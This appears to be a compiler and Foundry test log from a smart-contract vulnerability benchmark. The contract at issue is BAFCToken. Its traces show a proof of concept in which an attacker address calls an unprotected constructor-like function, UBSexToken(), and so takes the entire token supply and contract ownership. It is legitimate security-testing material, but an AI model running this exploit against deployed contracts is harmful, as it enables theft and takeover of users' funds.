@@ -1,0 +1,143 @@
+### ac_cve_extra__ethereum_0x9924a7e3a2756ab8b9a828485f052b6693aaa33e start 2026-12-03T15:58:01+00:00
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:127:7: Warning: Invoking events without "emit" prefix is deprecated.
+      FrozenFunds(target, freeze);
+      ^-------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:138:11: Warning: Invoking events without "emit" prefix is deprecated.
+          OwnershipTransferred(oldOwner, owner);
+          ^-----------------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:166:5: Warning: Invoking events without "emit" prefix is deprecated.
+    Transfer(_from, _to, _value);
+    ^--------------------------^
+Warning: Invoking events without "emit" prefix is deprecated.
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:173:5: Warning: Invoking events without "emit" prefix is deprecated.
+    Approval(msg.sender, _spender, _value);
+    ^------------------------------------^
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:36:3: Warning: No visibility specified. Defaulting to "public". 
+  function balanceOf(address who) constant returns (uint);
+  ^------------------------------------------------------^
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:37:3: Warning: No visibility specified. Defaulting to "public". 
+  function transfer(address to, uint value);
+  ^----------------------------------------^
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:40:3: Warning: No visibility specified. Defaulting to "public". 
+  function allowance(address owner, address spender) constant returns (uint);
+  ^-------------------------------------------------------------------------^
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:41:3: Warning: No visibility specified. Defaulting to "public". 
+  function transferFrom(address from, address to, uint value);
+  ^----------------------------------------------------------^
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:42:3: Warning: No visibility specified. Defaulting to "public". 
+  function approve(address spender, uint value);
+  ^--------------------------------------------^
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:108:3: Warning: No visibility specified. Defaulting to "public". 
+  function transfer(address _to, uint _value) onlyPayloadSize(2 * 32) unFrozenAccount onlyTransferable {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:118:3: Warning: No visibility specified. Defaulting to "public". 
+  function balanceOf(address _owner) view returns (uint balance) {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:130:3: Warning: No visibility specified. Defaulting to "public". 
+  function accountFrozenStatus(address target) view returns (bool frozen) {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:142:3: Warning: No visibility specified. Defaulting to "public". 
+  function switchLiquidity (bool _transferable) onlyOwner returns (bool success) {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:147:3: Warning: No visibility specified. Defaulting to "public". 
+  function liquidityStatus () view returns (bool _transferable) {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:157:3: Warning: No visibility specified. Defaulting to "public". 
+  function transferFrom(address _from, address _to, uint _value) onlyPayloadSize(3 * 32) unFrozenAccount onlyTransferable{
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:169:3: Warning: No visibility specified. Defaulting to "public". 
+  function approve(address _spender, uint _value) unFrozenAccount {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:176:3: Warning: No visibility specified. Defaulting to "public". 
+  function allowance(address _owner, address _spender) view returns (uint remaining) {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: No visibility specified. Defaulting to "public".
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:190:5: Warning: No visibility specified. Defaulting to "public". 
+    function UBSexToken() {
+    ^ (Relevant source part starts here and spans across multiple lines).
+Warning: Function state mutability can be restricted to pure
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:10:3: Warning: Function state mutability can be restricted to pure
+  function div(uint a, uint b) internal returns (uint) {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: Function state mutability can be restricted to pure
+contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol:26:3: Warning: Function state mutability can be restricted to pure
+  function assert(bool assertion) internal {
+  ^ (Relevant source part starts here and spans across multiple lines).
+Warning: AST source not found for /ws/c4/ac_cve_extra__ethereum_0x9924a7e3a2756ab8b9a828485f052b6693aaa33e/contracts/ethereum/cve_access_control/0x9924a7e3a2756ab8b9a828485f052b6693aaa33e_BAFCToken/BAFCToken.sol
+### build_exit=0
+No files changed, compilation skipped
+
+Ran 2 tests for poc/ac_cve_extra__ethereum_0x9924a7e3a2756ab8b9a828485f052b6693aaa33e/BAFCToken_poc.t.sol:BAFCToken_poc
+[PASS] test_UBSexToken_attackerGetsSupply() (gas: 106013)
+Traces:
+  [106013] BAFCToken_poc::test_UBSexToken_attackerGetsSupply()
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [70737] BAFCToken::UBSexToken()
+    │   └─ ← [Stop]
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2680] BAFCToken::balanceOf(0x0000000000000000000000000000000000000Bad) [staticcall]
+    │   └─ ← [Return] 190000000000000000000000000 [1.9e26]
+    ├─ [2348] BAFCToken::totalSupply() [staticcall]
+    │   └─ ← [Return] 190000000000000000000000000 [1.9e26]
+    ├─ [0] VM::assertEq(190000000000000000000000000 [1.9e26], 190000000000000000000000000 [1.9e26]) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2348] BAFCToken::totalSupply() [staticcall]
+    │   └─ ← [Return] 190000000000000000000000000 [1.9e26]
+    ├─ [0] VM::assertGt(190000000000000000000000000 [1.9e26], 0) [staticcall]
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+[PASS] test_UBSexToken_attackerTakesOwnership() (gas: 182119)
+Traces:
+  [182119] BAFCToken_poc::test_UBSexToken_attackerTakesOwnership()
+    ├─ [2655] BAFCToken::owner() [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000000
+    ├─ [0] VM::assertTrue(true) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [25185] BAFCToken::freezeAccount(0x000000000000000000000000000000000000bEEF, true)
+    │   ├─ emit InvalidCaller(caller: 0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Revert] EvmError: Revert
+    ├─ [0] VM::assertFalse(false, "privileged call blocked before") [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [70737] BAFCToken::UBSexToken()
+    │   └─ ← [Stop]
+    ├─ [0] VM::assertTrue(true, "unprivileged call to UBSexToken succeeds") [staticcall]
+    │   └─ ← [Return]
+    ├─ [2655] BAFCToken::owner() [staticcall]
+    │   └─ ← [Return] 0x0000000000000000000000000000000000000Bad
+    ├─ [0] VM::assertEq(0x0000000000000000000000000000000000000Bad, 0x0000000000000000000000000000000000000Bad, "attacker is now owner") [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [47759] BAFCToken::freezeAccount(0x000000000000000000000000000000000000bEEF, true)
+    │   ├─ emit FrozenFunds(target: 0x000000000000000000000000000000000000bEEF, frozen: true)
+    │   └─ ← [Stop]
+    ├─ [0] VM::assertTrue(true, "privileged call allowed after") [staticcall]
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+Suite result: ok. 2 passed; 0 failed; 0 skipped; finished in 889.20µs (536.00µs CPU time)
+
+Ran 1 test suite in 8.04ms (889.20µs CPU time): 2 tests passed, 0 failed, 0 skipped (2 total tests)
+### test_exit=0
